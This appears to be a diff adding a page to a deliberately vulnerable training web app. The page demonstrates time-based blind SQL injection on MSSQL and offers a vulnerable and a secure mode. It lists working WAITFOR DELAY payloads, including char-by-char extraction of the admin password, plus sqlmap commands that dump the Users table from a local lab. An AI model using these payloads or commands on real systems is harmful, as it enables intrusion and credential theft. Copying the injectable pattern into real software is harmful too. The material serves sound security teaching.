@@ -1,0 +1,186 @@
+@page
+@model ProfileModel
+@{
+    ViewData["Title"] = "User Profile";
+}
+<!-- VULNERABILITY TYPE: Blind Time-based SQL Injection (WAITFOR DELAY) -->
+
+<div class="row">
+    <div class="col-md-8 offset-md-2">
+        <div class="d-flex justify-content-between align-items-center mb-3">
+            <div>
+                <span class="vuln-type-badge time-based">Time-based Blind SQLi</span>
+                <h2 class="mb-0"><i class="bi bi-person-circle"></i> User Profile</h2>
+            </div>
+            <div class="btn-group">
+                <a href="/profile?username=@Uri.EscapeDataString(Model.Username)&mode=vuln"   class="btn @(Model.IsVulnMode ? "btn-danger"  : "btn-outline-danger")">🔴 Vulnerable</a>
+                <a href="/profile?username=@Uri.EscapeDataString(Model.Username)&mode=secure" class="btn @(!Model.IsVulnMode ? "btn-success" : "btn-outline-success")">🟢 Secure</a>
+            </div>
+        </div>
+
+        @if (Model.IsVulnMode)
+        {
+            <div class="alert alert-danger">
+                <strong><i class="bi bi-bug-fill"></i> VULNERABLE MODE</strong> — Username injected directly into SQL. Supports <strong>WAITFOR DELAY</strong> for time-based blind exfiltration.
+                <br>Try: <span class="payload-code">admin'; WAITFOR DELAY '0:0:5'--</span> → observe 5-second delay
+                <br>Try: <span class="payload-code">'; IF (SELECT COUNT(*) FROM secret_flags)>0 WAITFOR DELAY '0:0:3'--</span>
+            </div>
+        }
+        else
+        {
+            <div class="alert alert-success">
+                <strong><i class="bi bi-shield-check"></i> SECURE MODE</strong> — Input is validated against a whitelist regex <code>^[a-zA-Z0-9_]{1,50}$</code> before any SQL is executed. WAITFOR and special characters are rejected.
+            </div>
+        }
+
+        <!-- Username input -->
+        <div class="card bg-dark mb-4">
+            <div class="card-body">
+                <form method="get" action="/profile">
+                    <input type="hidden" name="mode" value="@Model.Mode" />
+                    <div class="input-group">
+                        <span class="input-group-text bg-secondary text-light">?username=</span>
+                        <input type="text"
+                               name="username"
+                               class="form-control bg-dark text-light border-secondary"
+                               value="@Model.Username"
+                               placeholder="username (try: admin'; WAITFOR DELAY '0:0:5'--)"
+                               autocomplete="off" />
+                        <button class="btn btn-warning fw-bold" type="submit">View Profile</button>
+                    </div>
+                </form>
+            </div>
+        </div>
+
+        <!-- Response time indicator (key for time-based blind) -->
+        @if (Model.ElapsedMs > 0)
+        {
+            var timeColor = Model.ElapsedMs > 3000 ? "text-danger fw-bold" : "text-success";
+            <div class="alert alert-dark border-info">
+                <i class="bi bi-stopwatch"></i>
+                Response time: <span class="@timeColor">@Model.ElapsedMs ms</span>
+                @if (Model.ElapsedMs > 3000)
+                {
+                    <span class="text-warning ms-2">⚠ Delay detected — possible time-based injection!</span>
+                }
+            </div>
+        }
+
+        @if (!string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-warning">
+                <i class="bi bi-exclamation-triangle"></i>
+                <pre class="mb-0 mt-1 text-danger small">@Model.ErrorMessage</pre>
+            </div>
+        }
+
+        @if (Model.Profile != null)
+        {
+            <div class="card bg-dark border-secondary">
+                <div class="card-body">
+                    <div class="row align-items-center">
+                        <div class="col-auto">
+                            <div class="bg-secondary rounded-circle d-flex align-items-center justify-content-center"
+                                 style="width:72px;height:72px;font-size:2rem">
+                                <i class="bi bi-person-fill text-light"></i>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <h4 class="text-light mb-1">@Model.Profile.Username</h4>
+                            <p class="text-muted mb-1">@(Model.Profile.Email ?? "No email")</p>
+                            <span class="badge @(Model.Profile.Role == "admin" ? "bg-danger" : "bg-secondary")">
+                                @Model.Profile.Role
+                            </span>
+                            <small class="text-muted ms-2">
+                                Member since @Model.Profile.CreatedAt.ToString("yyyy-MM-dd")
+                            </small>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        }
+        else if (!string.IsNullOrEmpty(Model.Username) && string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-secondary">
+                <i class="bi bi-info-circle"></i> No user found — but check the response time! A delay means the injection ran.
+            </div>
+        }
+
+        <!-- SQL query panel -->
+        @if (!string.IsNullOrEmpty(Model.LastSql))
+        {
+            <div class="accordion mt-3" id="sqlAccordion">
+                <div class="accordion-item">
+                    <h2 class="accordion-header">
+                        <button class="accordion-button collapsed" type="button"
+                                data-bs-toggle="collapse" data-bs-target="#sqlCollapse">
+                            <i class="bi bi-database-gear me-2"></i> Executed SQL
+                            @if (Model.IsVulnMode) { <span class="badge bg-danger ms-2">INJECTABLE</span> }
+                            else { <span class="badge bg-success ms-2">SAFE</span> }
+                        </button>
+                    </h2>
+                    <div id="sqlCollapse" class="accordion-collapse collapse show">
+                        <div class="accordion-body p-0">
+                            <pre class="sql-panel sql-display mb-0"><code class="language-sql">@Model.LastSql</code></pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        }
+
+        <!-- Exploitation guide -->
+        <div class="card bg-dark border-warning mt-4">
+            <div class="card-header text-warning fw-bold">
+                <i class="bi bi-terminal"></i> Time-Based Blind SQLi Guide (MSSQL WAITFOR DELAY)
+            </div>
+            <div class="card-body">
+                <div class="row">
+                    <div class="col-md-6">
+                        <h6 class="text-light">Concept</h6>
+                        <p class="text-muted small">
+                            No output is returned. Instead, we use <code>WAITFOR DELAY</code> to cause the DB to
+                            pause for a set time if a condition is TRUE. We measure the HTTP response time.
+                        </p>
+                        <table class="table table-dark table-sm">
+                            <thead><tr><th>Payload</th><th>Effect</th></tr></thead>
+                            <tbody>
+                                <tr>
+                                    <td><span class="payload-code">admin'; WAITFOR DELAY '0:0:5'--</span></td>
+                                    <td class="text-muted small">Unconditional 5s delay</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">'; IF (SELECT COUNT(*) FROM secret_flags)>0 WAITFOR DELAY '0:0:3'--</span></td>
+                                    <td class="text-muted small">Delay if secret_flags has rows</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">'; IF (SELECT SUBSTRING(password,1,1) FROM Users WHERE username='admin')='a' WAITFOR DELAY '0:0:3'--</span></td>
+                                    <td class="text-muted small">Extract password char-by-char</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">'; IF (ASCII(SUBSTRING((SELECT password FROM Users WHERE username='admin'),1,1)))>64 WAITFOR DELAY '0:0:3'--</span></td>
+                                    <td class="text-muted small">Binary search on ASCII value</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <div class="col-md-6">
+                        <h6 class="text-light">sqlmap (Time-based)</h6>
+                        <pre class="sql-panel small">sqlmap -u "http://localhost:8080/profile?username=admin&mode=vuln" \
+  --dbms=mssql \
+  -p username \
+  --technique=T \
+  --level=5 \
+  --time-sec=5 \
+  -D VulnShopDB -T Users \
+  --dump
+
+# With custom delay:
+sqlmap -u "http://localhost:8080/profile?username=admin&mode=vuln" \
+  --dbms=mssql -p username \
+  --technique=T --time-sec=3 --dbs</pre>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
